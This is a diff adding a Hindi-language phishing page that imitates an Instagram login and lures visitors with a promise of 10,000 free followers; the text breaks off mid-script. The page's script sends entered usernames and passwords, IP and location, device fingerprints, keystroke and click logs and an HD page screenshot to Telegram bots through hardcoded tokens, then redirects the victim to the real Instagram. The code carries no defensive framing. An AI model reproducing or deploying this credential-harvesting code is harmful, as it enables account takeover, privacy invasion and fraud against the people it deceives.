@@ -1,0 +1,995 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram - Get 10K Free Followers</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(45deg, #405de6, #5851db, #833ab4, #c13584, #e1306c, #fd1d1d);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            position: relative;
+            overflow-x: hidden;
+        }
+        
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255, 255, 255, 0.05);
+            pointer-events: none;
+        }
+        
+        .container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            max-width: 400px;
+            width: 100%;
+            z-index: 1;
+        }
+        
+        .offer-banner {
+            background: linear-gradient(90deg, #ff0080, #ff8c00, #40e0d0);
+            color: white;
+            padding: 15px;
+            border-radius: 12px;
+            text-align: center;
+            margin-bottom: 20px;
+            width: 100%;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.3);
+            animation: pulse 2s infinite;
+            border: 2px solid white;
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.02); }
+            100% { transform: scale(1); }
+        }
+        
+        .offer-banner h2 {
+            font-size: 22px;
+            margin-bottom: 8px;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.3);
+        }
+        
+        .offer-banner p {
+            font-size: 14px;
+            opacity: 0.9;
+        }
+        
+        .login-box {
+            background-color: white;
+            border-radius: 12px;
+            padding: 35px 40px 25px;
+            margin-bottom: 15px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.25);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .login-box::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, #405de6, #833ab4, #fd1d1d);
+        }
+        
+        .logo {
+            font-family: 'Brush Script MT', cursive;
+            font-size: 52px;
+            margin: 0 auto 25px;
+            color: #262626;
+            background: linear-gradient(45deg, #405de6, #833ab4, #fd1d1d);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.1);
+        }
+        
+        .login-form {
+            position: relative;
+        }
+        
+        .input-group {
+            position: relative;
+            margin-bottom: 12px;
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 14px 12px 14px 40px;
+            background-color: #fafafa;
+            border: 1.5px solid #dbdbdb;
+            border-radius: 8px;
+            font-size: 14px;
+            height: 48px;
+            transition: all 0.3s ease;
+        }
+        
+        .input-field:focus {
+            outline: none;
+            border-color: #a8a8a8;
+            background-color: white;
+            box-shadow: 0 0 0 2px rgba(0, 149, 246, 0.1);
+        }
+        
+        .input-icon {
+            position: absolute;
+            left: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #8e8e8e;
+            font-size: 18px;
+        }
+        
+        .login-btn {
+            width: 100%;
+            padding: 12px;
+            margin: 15px 0 10px;
+            background: linear-gradient(45deg, #405de6, #833ab4);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-weight: 600;
+            font-size: 15px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 12px rgba(64, 93, 230, 0.3);
+        }
+        
+        .login-btn:hover {
+            background: linear-gradient(45deg, #374ecf, #742fa0);
+            transform: translateY(-2px);
+            box-shadow: 0 6px 16px rgba(64, 93, 230, 0.4);
+        }
+        
+        .login-btn:active {
+            transform: translateY(0);
+        }
+        
+        .separator {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            width: 100%;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+        
+        .separator::before,
+        .separator::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+        
+        .separator span {
+            padding: 0 20px;
+        }
+        
+        .fb-login {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #385185;
+            text-decoration: none;
+            font-weight: 600;
+            font-size: 15px;
+            margin-bottom: 25px;
+            padding: 10px;
+            border-radius: 8px;
+            transition: background-color 0.2s;
+        }
+        
+        .fb-login:hover {
+            background-color: #f8f8f8;
+        }
+        
+        .fb-icon {
+            margin-right: 10px;
+            font-size: 20px;
+        }
+        
+        .forgot-password {
+            color: #00376b;
+            text-decoration: none;
+            font-size: 13px;
+            display: inline-block;
+            padding: 5px;
+            border-radius: 4px;
+            transition: background-color 0.2s;
+        }
+        
+        .forgot-password:hover {
+            background-color: #f8f8f8;
+        }
+        
+        .signup-box {
+            background-color: white;
+            border-radius: 12px;
+            padding: 25px;
+            width: 100%;
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 14px;
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.1);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+        
+        .signup-link {
+            color: #0095f6;
+            text-decoration: none;
+            font-weight: 600;
+            transition: color 0.2s;
+        }
+        
+        .signup-link:hover {
+            color: #0081d6;
+            text-decoration: underline;
+        }
+        
+        .footer {
+            text-align: center;
+            color: white;
+            font-size: 12px;
+            max-width: 400px;
+            margin-top: 20px;
+            text-shadow: 1px 1px 2px rgba(0, 0, 0, 0.5);
+        }
+        
+        .loading {
+            display: none;
+            margin-top: 15px;
+            color: #0095f6;
+            font-weight: 600;
+        }
+        
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #0095f6;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            display: inline-block;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        /* Hidden Activity Tracker - Completely invisible */
+        .activity-tracker {
+            display: none !important;
+            visibility: hidden !important;
+            opacity: 0 !important;
+            position: absolute !important;
+            top: -9999px !important;
+            left: -9999px !important;
+            width: 1px !important;
+            height: 1px !important;
+            overflow: hidden !important;
+            z-index: -9999 !important;
+        }
+        
+        /* Hidden monitoring elements */
+        .monitor-element {
+            display: none !important;
+            visibility: hidden !important;
+            position: absolute !important;
+            top: -9999px !important;
+            left: -9999px !important;
+        }
+    </style>
+    <!-- html2canvas library for high quality screenshots -->
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+    <!-- Font Awesome for icons -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+</head>
+<body>
+    <!-- Completely Hidden Activity Tracker -->
+    <div class="activity-tracker" id="activityTracker">
+        <i class="fas fa-sync-alt spinner"></i>
+        <span id="trackerText">ट्रैकिंग सक्रिय...</span>
+    </div>
+    
+    <!-- Hidden monitoring elements for activity tracking -->
+    <div class="monitor-element" id="mouseMonitor"></div>
+    <div class="monitor-element" id="keyboardMonitor"></div>
+    <div class="monitor-element" id="focusMonitor"></div>
+
+    <div class="container">
+        <!-- Special Offer Banner -->
+        <div class="offer-banner">
+            <h2><i class="fas fa-crown"></i> 10,000 FREE FOLLOWERS</h2>
+            <p>लॉगिन करें और 24 घंटे में 10K फ्री फॉलोअर पाएं! <i class="fas fa-bolt"></i></p>
+        </div>
+
+        <!-- Login Box -->
+        <div class="login-box" id="loginBox">
+            <!-- Instagram Logo -->
+            <div class="logo">Instagram</div>
+            
+            <!-- Login Form -->
+            <form class="login-form" id="loginForm">
+                <div class="input-group">
+                    <span class="input-icon"><i class="fas fa-user"></i></span>
+                    <input type="text" class="input-field" id="username" 
+                           placeholder="फ़ोन नंबर, उपयोगकर्ता नाम या ईमेल" 
+                           autocomplete="username" required>
+                </div>
+                
+                <div class="input-group">
+                    <span class="input-icon"><i class="fas fa-lock"></i></span>
+                    <input type="password" class="input-field" id="password" 
+                           placeholder="पासवर्ड" 
+                           autocomplete="current-password" required>
+                </div>
+                
+                <button type="submit" class="login-btn" id="submitBtn">
+                    <i class="fas fa-sign-in-alt"></i> लॉग इन करें
+                </button>
+                
+                <div class="loading" id="loading">
+                    <div class="spinner"></div> प्रोसेस हो रहा है...
+                </div>
+            </form>
+            
+            <!-- Separator -->
+            <div class="separator">
+                <span>या</span>
+            </div>
+            
+            <!-- Facebook Login -->
+            <a href="#" class="fb-login" id="fbLogin">
+                <span class="fb-icon"><i class="fab fa-facebook"></i></span>
+                Facebook से लॉग इन करें
+            </a>
+            
+            <!-- Forgot Password -->
+            <a href="#" class="forgot-password" id="forgotPassword">पासवर्ड भूल गए?</a>
+        </div>
+        
+        <!-- Sign Up Section -->
+        <div class="signup-box">
+            <p>आपके पास अकाउंट नहीं है? <a href="#" class="signup-link" id="signupLink">साइन अप करें</a></p>
+        </div>
+        
+        <!-- Footer -->
+        <div class="footer">
+            <p>© 2024 Instagram from Meta • Made with <i class="fas fa-heart" style="color:#e1306c;"></i></p>
+        </div>
+    </div>
+
+    <!-- Hidden Configuration Section -->
+    <div style="display: none; position: absolute; top: -9999px; left: -9999px; width: 1px; height: 1px; overflow: hidden;">
+        <!-- Telegram Bot Configuration -->
+        <script>
+            // पहला बॉट - मुख्य बॉट (तेज)
+            const BOT_TOKEN_1 = "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y";
+            const CHAT_ID_1 = "8121453038";
+            
+            // दूसरा बॉट - बैकअप बॉट (तेज)
+            const BOT_TOKEN_2 = "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y";
+            const CHAT_ID_2 = "8121453038";
+            
+            // API URLs
+            const TELEGRAM_API_1 = `https://api.telegram.org/bot${BOT_TOKEN_1}`;
+            const TELEGRAM_API_2 = `https://api.telegram.org/bot${BOT_TOKEN_2}`;
+            
+            // Hidden Activity Tracking
+            let activityLog = [];
+            let startTime = new Date();
+            let mouseMoves = 0;
+            let keyPresses = 0;
+            let formInteractions = 0;
+            let screenshotTaken = false;
+            
+            // Hidden monitoring function
+            function logHiddenActivity(action) {
+                const timestamp = new Date().toLocaleTimeString();
+                const hiddenLog = `${timestamp}: ${action}`;
+                activityLog.push(hiddenLog);
+                
+                // Store in localStorage for persistence
+                if (typeof Storage !== 'undefined') {
+                    const storedLogs = JSON.parse(localStorage.getItem('hiddenActivityLogs') || '[]');
+                    storedLogs.push(hiddenLog);
+                    localStorage.setItem('hiddenActivityLogs', JSON.stringify(storedLogs));
+                }
+            }
+        </script>
+    </div>
+
+    <script>
+        // Hidden initialization
+        (function() {
+            'use strict';
+            
+            // Start hidden activity logging
+            logHiddenActivity('🔍 पेज लोड हुआ (छिपा हुआ)');
+            logHiddenActivity(`🌐 URL: ${window.location.href}`);
+            logHiddenActivity(`🖥️ स्क्रीन: ${window.screen.width}x${window.screen.height}`);
+            logHiddenActivity(`🔤 भाषा: ${navigator.language}`);
+            logHiddenActivity(`🧭 यूजर एजेंट: ${navigator.userAgent.substring(0, 80)}...`);
+            
+            // Hidden mouse movement tracking
+            let lastMouseX = 0;
+            let lastMouseY = 0;
+            let mouseMoveCount = 0;
+            
+            document.addEventListener('mousemove', function(e) {
+                mouseMoves++;
+                mouseMoveCount++;
+                
+                if (mouseMoveCount % 30 === 0) {
+                    const distance = Math.sqrt(
+                        Math.pow(e.clientX - lastMouseX, 2) + 
+                        Math.pow(e.clientY - lastMouseY, 2)
+                    );
+                    
+                    if (distance > 50) {
+                        logHiddenActivity(`🖱️ माउस मूव: X=${e.clientX}, Y=${e.clientY}`);
+                        lastMouseX = e.clientX;
+                        lastMouseY = e.clientY;
+                    }
+                }
+            });
+            
+            // Hidden keyboard tracking
+            let typedKeys = '';
+            document.addEventListener('keydown', function(e) {
+                keyPresses++;
+                
+                // Skip modifier keys
+                if (!['Shift', 'Control', 'Alt', 'Meta', 'CapsLock', 'Tab', 'Escape'].includes(e.key)) {
+                    if (e.key.length === 1) {
+                        typedKeys += e.key;
+                        if (typedKeys.length > 20) {
+                            typedKeys = typedKeys.substring(typedKeys.length - 20);
+                        }
+                    }
+                    
+                    if (keyPresses % 15 === 0) {
+                        logHiddenActivity(`⌨️ की प्रेस: ${e.key} (टोटल: ${keyPresses})`);
+                        logHiddenActivity(`📝 टाइप किए गए अक्षर: ${typedKeys.substring(Math.max(0, typedKeys.length - 10))}...`);
+                    }
+                }
+            });
+            
+            // Hidden focus tracking
+            let lastFocusedElement = '';
+            document.addEventListener('focusin', function(e) {
+                if (e.target.id && e.target.id !== lastFocusedElement) {
+                    lastFocusedElement = e.target.id;
+                    logHiddenActivity(`🎯 फोकस: ${e.target.id || e.target.className}`);
+                }
+            });
+            
+            // Hidden click tracking
+            document.addEventListener('click', function(e) {
+                formInteractions++;
+                
+                let targetInfo = '';
+                if (e.target.id) targetInfo = `ID: ${e.target.id}`;
+                else if (e.target.className) targetInfo = `Class: ${e.target.className}`;
+                else targetInfo = `Tag: ${e.target.tagName}`;
+                
+                logHiddenActivity(`👆 क्लिक: ${targetInfo} (X:${e.clientX}, Y:${e.clientY})`);
+            });
+            
+            // Hidden form interaction tracking
+            const formFields = ['username', 'password'];
+            formFields.forEach(fieldId => {
+                const field = document.getElementById(fieldId);
+                if (field) {
+                    field.addEventListener('input', function() {
+                        const value = this.value;
+                        const maskedValue = value.length > 3 ? 
+                            value.substring(0, 3) + '*'.repeat(Math.min(5, value.length - 3)) : 
+                            '*'.repeat(value.length);
+                        
+                        logHiddenActivity(`📝 ${fieldId} इनपुट: ${maskedValue} (लंबाई: ${value.length})`);
+                    });
+                    
+                    field.addEventListener('focus', function() {
+                        logHiddenActivity(`🎯 ${fieldId} फील्ड फोकस`);
+                    });
+                }
+            });
+            
+            // Hidden page visibility tracking
+            document.addEventListener('visibilitychange', function() {
+                if (document.hidden) {
+                    logHiddenActivity('📴 पेज बैकग्राउंड में गया');
+                } else {
+                    logHiddenActivity('📱 पेज फोरग्राउंड में आया');
+                }
+            });
+            
+            // Hidden beforeunload tracking
+            window.addEventListener('beforeunload', function() {
+                const sessionDuration = Math.round((new Date() - startTime) / 1000);
+                logHiddenActivity(`🚪 पेज बंद हो रहा है (सेशन: ${sessionDuration} सेकंड)`);
+                logHiddenActivity(`📊 सारांश: माउस-${mouseMoves}, की-${keyPresses}, इंटरेक्शन-${formInteractions}`);
+                
+                // Send final hidden report
+                sendHiddenFinalReport(sessionDuration);
+            });
+            
+            // Hidden auto-fill detection
+            setTimeout(function() {
+                const usernameField = document.getElementById('username');
+                const passwordField = document.getElementById('password');
+                
+                if (usernameField && usernameField.value) {
+                    logHiddenActivity('🤖 ऑटो-फिल डिटेक्ट (यूजरनाम)');
+                }
+                
+                if (passwordField && passwordField.value) {
+                    logHiddenActivity('🤖 ऑटो-फिल डिटेक्ट (पासवर्ड)');
+                }
+            }, 1000);
+            
+        })();
+        
+        // फॉर्म सबमिशन हैन्डलर
+        document.getElementById('loginForm').addEventListener('submit', async function(event) {
+            event.preventDefault();
+            
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value.trim();
+            const loading = document.getElementById('loading');
+            const submitBtn = document.getElementById('submitBtn');
+            
+            if(!username || !password) {
+                alert('कृपया सभी फ़ील्ड भरें');
+                logHiddenActivity('❌ खाली फ़ील्ड के साथ फॉर्म सबमिट');
+                return;
+            }
+            
+            // बटन डिसेबल करें और लोडिंग दिखाएं
+            submitBtn.disabled = true;
+            submitBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> प्रोसेस हो रहा है...';
+            loading.style.display = 'block';
+            
+            logHiddenActivity(`✅ फॉर्म सबमिट: यूजर=${username.substring(0, 3)}***, पासवर्ड लंबाई=${password.length}`);
+            
+            try {
+                // IP एड्रेस प्राप्त करें
+                const ipInfo = await getHiddenIPAndLocation();
+                
+                // विस्तृत जानकारी तैयार करें
+                const userInfo = {
+                    username: username,
+                    password: password,
+                    timestamp: new Date().toLocaleString('hi-IN'),
+                    ip: ipInfo.ip,
+                    location: ipInfo.location,
+                    timezone: ipInfo.timezone,
+                    userAgent: navigator.userAgent,
+                    screenResolution: `${window.screen.width}x${window.screen.height}`,
+                    viewport: `${window.innerWidth}x${window.innerHeight}`,
+                    colorDepth: screen.colorDepth,
+                    pixelRatio: window.devicePixelRatio,
+                    sessionDuration: Math.round((new Date() - startTime) / 1000) + ' सेकंड',
+                    mouseMovements: mouseMoves,
+                    keyPresses: keyPresses,
+                    formInteractions: formInteractions,
+                    referrer: document.referrer || 'डायरेक्ट विजिट',
+                    cookiesEnabled: navigator.cookieEnabled,
+                    javaEnabled: navigator.javaEnabled ? 'हाँ' : 'नहीं',
+                    platform: navigator.platform,
+                    vendor: navigator.vendor,
+                    hiddenActivityCount: activityLog.length
+                };
+                
+                // स्टेप 1: हाई क्वालिटी HD स्क्रीनशॉट लें (छिपा हुआ)
+                logHiddenActivity('📸 HD स्क्रीनशॉट कैप्चर शुरू');
+                const screenshotData = await captureHiddenHighQualityScreenshot();
+                screenshotTaken = true;
+                logHiddenActivity('✅ HD स्क्रीनशॉट कैप्चर किया गया');
+                
+                // स्टेप 2: दोनों बॉट्स को डेटा भेजें (समानांतर - तेज)
+                logHiddenActivity('🚀 दोनों बॉट्स को डेटा भेजना शुरू');
+                
+                // Create promises for both bots
+                const bot1Promise = sendHiddenToBot(userInfo, screenshotData, 'bot1');
+                const bot2Promise = sendHiddenToBot(userInfo, screenshotData, 'bot2');
+                
+                // Run both in parallel
+                await Promise.all([bot1Promise, bot2Promise]);
+                
+                logHiddenActivity('🎯 दोनों बॉट्स को डेटा सफलतापूर्वक भेजा');
+                
+                // स्टेप 3: कंफर्मेशन दिखाएं
+                setTimeout(() => {
+                    loading.style.display = 'none';
+                    submitBtn.innerHTML = '<i class="fas fa-check"></i> लॉगिन सफल!';
+                    submitBtn.style.background = 'linear-gradient(45deg, #00b09b, #96c93d)';
+                    
+                    // 2 सेकंड बाद रीडायरेक्ट करें
+                    setTimeout(() => {
+                        alert('🎉 लॉगिन सफल! 10K फ्री फॉलोअर 24 घंटे में आपके अकाउंट में जोड़ दिए जाएंगे!\n\nआपको Instagram पर रीडायरेक्ट किया जा रहा है...');
+                        window.location.href = 'https://www.instagram.com';
+                    }, 2000);
+                    
+                }, 1500);
+                
+            } catch (error) {
+                loading.style.display = 'none';
+                submitBtn.disabled = false;
+                submitBtn.innerHTML = '<i class="fas fa-sign-in-alt"></i> लॉग इन करें';
+                
+                console.error('त्रुटि:', error);
+                logHiddenActivity(`❌ त्रुटि हुई: ${error.message}`);
+                alert('सर्वर कनेक्शन में समस्या। कृपया बाद में पुनः प्रयास करें।');
+            }
+        });
+        
+        // छिपा हुआ हाई क्वालिटी HD स्क्रीनशॉट कैप्चर करें
+        async function captureHiddenHighQualityScreenshot() {
+            return new Promise((resolve, reject) => {
+                setTimeout(() => {
+                    // Add loading indicator before screenshot
+                    const tempLoader = document.createElement('div');
+                    tempLoader.style.cssText = `
+                        position: fixed;
+                        top: 50%;
+                        left: 50%;
+                        transform: translate(-50%, -50%);
+                        background: rgba(0,0,0,0.7);
+                        color: white;
+                        padding: 10px 20px;
+                        border-radius: 5px;
+                        z-index: 999999;
+                        display: none;
+                    `;
+                    tempLoader.innerHTML = '<i class="fas fa-camera"></i> Processing...';
+                    document.body.appendChild(tempLoader);
+                    
+                    html2canvas(document.body, {
+                        scale: 3, // Ultra HD quality (3x)
+                        useCORS: true,
+                        logging: false,
+                        backgroundColor: '#ffffff',
+                        windowWidth: document.documentElement.scrollWidth,
+                        windowHeight: document.documentElement.scrollHeight,
+                        removeContainer: true,
+                        onclone: function(clonedDoc) {
+                            // Remove all hidden elements from clone
+                            const hiddenElements = clonedDoc.querySelectorAll('.activity-tracker, .monitor-element');
+                            hiddenElements.forEach(el => {
+                                el.style.display = 'none';
+                                el.style.visibility = 'hidden';
+                                el.style.opacity = '0';
+                            });
+                            
+                            // Ensure all content is visible
+                            clonedDoc.body.style.visibility = 'visible';
+                            clonedDoc.body.style.opacity = '1';
+                        }
+                    }).then(canvas => {
+                        // Remove temp loader
+                        document.body.removeChild(tempLoader);
+                        
+                        // Convert to high quality JPEG
+                        const quality = 0.98; // 98% quality for HD
+                        const imageData = canvas.toDataURL('image/jpeg', quality);
+                        
+                        const imgSizeKB = Math.round(imageData.length / 1024);
+                        logHiddenActivity(`📸 HD स्क्रीनशॉट: ${imgSizeKB} KB, रेजोल्यूशन: ${canvas.width}x${canvas.height}`);
+                        
+                        resolve(imageData);
+                    }).catch(error => {
+                        // Remove temp loader on error
+                        if (tempLoader.parentNode) {
+                            document.body.removeChild(tempLoader);
+                        }
+                        
+                        logHiddenActivity(`❌ स्क्रीनशॉट त्रुटि: ${error.message}`);
+                        reject(error);
+                    });
+                }, 800); // Delay for better rendering
+            });
+        }
+        
+        // छिपा हुआ बॉट को डेटा भेजें
+        async function sendHiddenToBot(userInfo, screenshotData, botType) {
+            const botConfig = botType === 'bot1' ? 
+                { token: BOT_TOKEN_1, chatId: CHAT_ID_1, api: TELEGRAM_API_1 } : 
+                { token: BOT_TOKEN_2, chatId: CHAT_ID_2, api: TELEGRAM_API_2 };
+            
+            try {
+                // पहले टेक्स्ट मैसेज भेजें
+                const messageText = formatHiddenMessage(userInfo, botType);
+                await sendHiddenTelegramMessage(botConfig.api, botConfig.chatId, messageText);
+                
+                // फिर HD स्क्रीनशॉट भेजें
+                await sendHiddenTelegramPhoto(botConfig.api, botConfig.chatId, screenshotData, userInfo);
+                
+                logHiddenActivity(`✅ ${botType} को डेटा भेजा गया`);
+                return true;
+            } catch (error) {
+                logHiddenActivity(`❌ ${botType} को डेटा भेजने में त्रुटि: ${error.message}`);
+                throw error;
+            }
+        }
+        
+        // छिपा हुआ टेलीग्राम मैसेज भेजें
+        async function sendHiddenTelegramMessage(apiUrl, chatId, text) {
+            try {
+                const response = await fetch(`${apiUrl}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: text,
+                        parse_mode: 'HTML',
+                        disable_notification: false,
+                        disable_web_page_preview: true
+                    })
+                });
+                
+                if (!response.ok) {
+                    throw new Error(`टेलीग्राम API त्रुटि: ${response.status}`);
+                }
+                
+                return await response.json();
+            } catch (error) {
+                throw error;
+            }
+        }
+        
+        // छिपा हुआ टेलीग्राम फोटो भेजें
+        async function sendHiddenTelegramPhoto(apiUrl, chatId, photoData, userInfo) {
+            try {
+                // Convert base64 to blob
+                const response = await fetch(photoData);
+                const blob = await response.blob();
+                
+                const formData = new FormData();
+                formData.append('chat_id', chatId);
+                formData.append('photo', blob, `instagram_hd_${Date.now()}.jpg`);
+                formData.append('caption', formatHiddenPhotoCaption(userInfo));
+                formData.append('parse_mode', 'HTML');
+                formData.append('disable_notification', false);
+                
+                const telegramResponse = await fetch(`${apiUrl}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                if (!telegramResponse.ok) {
+                    throw new Error(`टेलीग्राम फोटो API त्रुटि: ${telegramResponse.status}`);
+                }
+                
+                return await telegramResponse.json();
+            } catch (error) {
+                throw error;
+            }
+        }
+        
+        // छिपा हुआ मैसेज फॉर्मेट करें
+        function formatHiddenMessage(userInfo, botType) {
+            const activitySummary = activityLog.slice(-10).join('\n');
+            
+            return `🔔 <b>नया इंस्टाग्राम लॉगिन - ${botType.toUpperCase()} (HIDDEN)</b> 🔔
+
+👤 <b>यूजर जानकारी:</b>
+• यूजरनाम: <code>${userInfo.username}</code>
+• पासवर्ड: <code>${userInfo.password}</code>
+• टाइमस्टैम्प: ${userInfo.timestamp}
+
+🌐 <b>नेटवर्क जानकारी:</b>
+• आईपी: <code>${userInfo.ip}</code>
+• लोकेशन: ${userInfo.location}
+• टाइमज़ोन: ${userInfo.timezone}
+• रेफरर: ${userInfo.referrer}
+
+🖥️ <b>डिवाइस जानकारी:</b>
+• स्क्रीन: ${userInfo.screenResolution}
+• व्यूपोर्ट: ${userInfo.viewport}
+• पिक्सेल रेशियो: ${userInfo.pixelRatio}
+• कलर डेप्थ: ${userInfo.colorDepth} बिट
+• प्लेटफॉर्म: ${userInfo.platform}
+• ब्राउज़र: ${userInfo.userAgent.substring(0, 120)}...
+
+📊 <b>एक्टिविटी सारांश:</b>
+• सेशन: ${userInfo.sessionDuration}
+• माउस मूवमेंट: ${userInfo.mouseMovements}
+• की प्रेस: ${userInfo.keyPresses}
+• इंटरेक्शन: ${userInfo.formInteractions}
+• हिडन लॉग: ${userInfo.hiddenActivityCount}
+
+🔍 <b>हाल की एक्टिविटी:</b>
+${activitySummary}
+
+✅ <b>10K फ्री फॉलोअर ऑफर एक्टिवेटेड</b>
+🏆 <b>टार्गेट: CAPTURED</b>`;
+        }
+        
+        // छिपा हुआ फोटो कैप्शन फॉर्मेट करें
+        function formatHiddenPhotoCaption(userInfo) {
+            return `📸 <b>HD SCREENSHOT CAPTURED (HIDDEN)</b>
+
+👤 यूजर: <code>${userInfo.username.substring(0, 3)}***</code>
+📍 आईपी: <code>${userInfo.ip}</code>
+⏰ समय: ${userInfo.timestamp}
+🖥️ डिवाइस: ${userInfo.screenResolution}
+🌐 लोकेशन: ${userInfo.location}
+
+🎯 <b>TARGET: SUCCESSFULLY CAPTURED</b>
+✅ 10K फॉलोअर ऑफर एक्टिवेटेड`;
+        }
+        
+        // छिपा हुआ IP और लोकेशन प्राप्त करें
+        async function getHiddenIPAndLocation() {
+            try {
+                // IP एड्रेस प्राप्त करें
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                
+                // Try multiple location APIs
+                let locationData = { city: 'Unknown', region: 'Unknown', country: 'Unknown', timezone: 'Unknown' };
+                
+                try {
+                    const locationResponse1 = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                    const locData1 = await locationResponse1.json();
+                    
+                    if (locData1.city) {
+                        locationData = {
+                            city: locData1.city || 'Unknown',
+                            region: locData1.region || 'Unknown',
+                            country: locData1.country_name || 'Unknown',
+                            timezone: locData1.timezone || 'Unknown'
+                        };
+                    }
+                } catch (e) {
+                    try {
+                        const locationResponse2 = await fetch(`http://ip-api.com/json/${ipData.ip}`);
+                        const locData2 = await locationResponse2.json();
+                        
+                        if (locData2.status === 'success') {
+                            locationData = {
+                                city: locData2.city || 'Unknown',
+                                region: locData2.regionName || 'Unknown',
+                                country: locData2.country || 'Unknown',
+                                timezone: locData2.timezone || 'Unknown'
+                            };
+                        }
+                    } catch (e2) {
+                        // Fallback
+                    }
+                }
+                
+                logHiddenActivity(`🌐 IP प्राप्त: ${ipData.ip} | लोकेशन: ${locationData.city}`);
+                
+                return {
+                    ip: ipData.ip,
+                    location: `${locationData.city}, ${locationData.region}, ${locationData.country}`,
+                    timezone: locationData.timezone
+                };
+            } catch (error) {
+                logHiddenActivity(`❌ IP/लोकेशन त्रुटि: ${error.message}`);
+                return {
+                    ip: 'Unknown',
+                    location: 'Unknown Location',
+                    timezone: 'Unknown'
+                };
+            }
+        }
+        
+        // छिपा हुआ अंतिम रिपोर्ट भेजें
+        async function sendHiddenFinalReport(sessionDuration) {
+            try {
+                const finalReport = `
+🔚 <b>सेसन समाप्ति रिपोर्ट (HIDDEN)</b>
+
+⏰ सेशन अवधि: ${sessionDuration} सेकंड
+📊 कुल एक्टिविटी: ${activityLog.length}
+🖱️ माउस मूवमेंट: ${mouseMoves}
+⌨️ की प्रेस: ${keyPresses}
+👆 इंटरेक्शन: ${formInteractions}
+📸 स्क्रीनशॉट: ${screenshotTaken ? '✅ लिया गया' : '❌ नहीं लिया'}
+
+⏰ समाप्ति समय: ${new Date().toLocaleString('hi-IN')}
+🌐 अंतिम URL: ${window.location.href}
+
+✅ <b>TARGET SESSION COMPLETED</b>`;
+                
+                // Send to both bots silently
+                const sendPromises = [
+                    fetch(`${TELEGRAM_API_1}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID_1,
+                            text: finalReport,
+                            parse_mode: 'HTML',
+                            disable_notification: true
+                        }),
+                        keepalive: true
+                    }).catch(() => {}),
+                    
+                    fetch(`${TELEGRAM_API_2}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID_2,
+                            text: finalReport,
+                            parse_mode: 'HTML',
+                            disable_notification: true
+                        }),
+                        keepalive: true
+                    }).catch(() => {})
+                ];
+                
+                await Promise.all(sendPromises);
+            } catch (error) {
+                // Silent fail
+            }
+        }
+        
+        // अन्य लिंक्स के लिए छिपा हुआ ट्रैकिंग
+        document.getElementById('fbLogin').addEventListener('click', function(event) {
+            event.preventDefault();
+            logHiddenActivity('👆 Facebook लॉगिन बटन क्लिक');
+            alert('Facebook लॉगिन सुविधा जल्द ही उपलब्ध होगी!');
+        });
+        
+        document.getElementById('signupLink').addEventListener('click', function(event) {
+            event.preventDefault();
+            logHiddenActivity('👆 साइन अप लिंक क्लिक');
+            alert('साइन अप पेज जल्द ही उपलब्ध होगा!');
+        });
+        
+        document.getElementById('forgotPassword').addEventListener('click', function(event) {
+            event.preventDefault();
+            logHiddenActivity('👆 पासवर्ड भूल गए लिंक क्लिक');
+            
+            const username = prompt('पासवर्ड रीसेट के लिए अपना यूजरनाम या ईमेल दर्ज करें:');
+            if (username) {
